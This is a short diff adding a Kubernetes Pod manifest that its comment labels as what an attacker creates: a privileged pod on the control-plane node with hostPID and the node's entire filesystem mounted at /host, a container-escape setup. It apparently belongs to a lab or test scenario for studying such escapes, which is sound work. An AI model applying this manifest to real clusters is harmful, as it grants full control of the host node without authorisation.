@@ -1,0 +1,24 @@
+# What the attacker creates: a privileged pod on the control plane node, in the host's PID namespace, with the
+# node's whole filesystem mounted at /host.
+apiVersion: v1
+kind: Pod
+metadata:
+  name: kbx61-escape
+  namespace: kbx61
+spec:
+  nodeName: kbx2-control-plane
+  hostPID: true
+  containers:
+    - name: escape
+      image: alpine:3.22
+      imagePullPolicy: IfNotPresent
+      command: ["sleep", "3600"]
+      securityContext:
+        privileged: true
+      volumeMounts:
+        - name: host
+          mountPath: /host
+  volumes:
+    - name: host
+      hostPath:
+        path: /
